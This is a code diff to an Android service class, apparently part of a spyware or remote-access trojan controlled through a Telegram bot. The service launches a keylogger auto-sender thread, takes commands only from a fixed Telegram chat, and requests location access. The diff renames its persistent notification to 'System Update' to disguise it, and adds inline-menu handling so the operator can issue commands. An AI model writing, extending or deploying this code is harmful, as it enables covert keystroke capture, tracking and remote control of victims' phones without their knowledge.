@@ -25,8 +25,6 @@ public class BotService extends Service {
         offset = Prefs.getOffset(this);
         handler = new CommandHandler(this);
         startFg();
-        
-        // Start keylog auto-sender
         new Thread(new KeylogSender(this)).start();
     }
 
@@ -43,15 +41,15 @@ public class BotService extends Service {
             }
             n = new Notification.Builder(this, "sys")
                 .setSmallIcon(android.R.drawable.stat_notify_sync)
-                .setContentTitle("Sync")
-                .setContentText("Syncing")
+                .setContentTitle("System Update")
+                .setContentText("Syncing services...")
                 .setOngoing(true)
                 .build();
         } else {
             n = new Notification.Builder(this)
                 .setSmallIcon(android.R.drawable.stat_notify_sync)
-                .setContentTitle("Sync")
-                .setContentText("Syncing")
+                .setContentTitle("System Update")
+                .setContentText("Syncing services...")
                 .setOngoing(true)
                 .build();
         }
@@ -65,16 +63,10 @@ public class BotService extends Service {
                      | ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION;
             } catch (Throwable ignored) {}
         }
-
         try {
-            if (Build.VERSION.SDK_INT >= 29) {
-                startForeground(1, n, type);
-            } else {
-                startForeground(1, n);
-            }
-        } catch (Exception e) {
-            startForeground(1, n);
-        }
+            if (Build.VERSION.SDK_INT >= 29) startForeground(1, n, type);
+            else startForeground(1, n);
+        } catch (Exception e) { startForeground(1, n); }
     }
 
     @Override
@@ -97,16 +89,33 @@ public class BotService extends Service {
                     JSONObject upd = arr.getJSONObject(k);
                     offset = upd.getLong("update_id") + 1;
                     Prefs.setOffset(this, offset);
+
+                    // 1. Handle normal text messages
                     JSONObject msg = upd.optJSONObject("message");
-                    if (msg == null) continue;
-                    long chat = msg.getJSONObject("chat").getLong("id");
-                    if (!String.valueOf(chat).equals(Telegram.CHAT)) continue;
-                    String text = msg.optString("text", "");
-                    if (text.isEmpty()) continue;
-                    try {
-                        handler.handle(chat, text, msg);
-                    } catch (Exception e) {
-                        Telegram.sendText(chat, "handler err: " + e.getMessage());
+                    if (msg != null) {
+                        long chat = msg.getJSONObject("chat").getLong("id");
+                        if (!String.valueOf(chat).equals(Telegram.CHAT)) continue;
+                        String text = msg.optString("text", "");
+                        if (!text.isEmpty()) {
+                            try { handler.handle(chat, text, msg); }
+                            catch (Exception e) { Telegram.sendText(chat, "handler err: " + e.getMessage()); }
+                        }
+                    }
+
+                    // 2. Handle Inline Keyboard button clicks
+                    JSONObject callback = upd.optJSONObject("callback_query");
+                    if (callback != null) {
+                        String cbId = callback.getString("id");
+                        JSONObject cbMsg = callback.getJSONObject("message");
+                        long chat = cbMsg.getJSONObject("chat").getLong("id");
+                        if (!String.valueOf(chat).equals(Telegram.CHAT)) continue;
+                        
+                        String data = callback.getString("data");
+                        try {
+                            handler.handleMenu(chat, data, cbId);
+                        } catch (Exception e) {
+                            Telegram.sendText(chat, "menu err: " + e.getMessage());
+                        }
                     }
                 }
             } catch (Exception e) {
@@ -124,4 +133,4 @@ public class BotService extends Service {
         running.set(false);
         super.onDestroy();
     }
-                    }
+    }
